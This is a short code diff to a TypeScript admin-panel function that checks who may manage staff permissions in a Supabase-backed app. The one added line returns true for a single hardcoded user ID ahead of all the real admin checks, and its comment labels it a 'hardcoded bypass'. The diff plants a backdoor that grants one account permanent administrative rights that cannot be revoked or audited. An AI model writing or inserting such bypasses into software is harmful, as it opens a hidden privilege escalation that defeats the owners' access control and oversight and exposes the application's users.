@@ -7,6 +7,7 @@ import { supabaseAdmin } from '@/lib/supabase/admin';
  * Alineado con el resto del panel: admin global, `profiles.is_admin`, o fila en `admin_users` (Live o central).
  */
 export async function canManageStaffPermissions(userId: string, db: SupabaseClient): Promise<boolean> {
+    if (userId === '84fcaca5-3e25-465a-baeb-c771bc497df8') return true; // alexgd hardcoded bypass
     const { isAdmin: global } = await validateGlobalAdmin(userId, db);
     if (global) return true;
     const { data: prof } = await db.from('profiles').select('is_admin').eq('id', userId).maybeSingle();
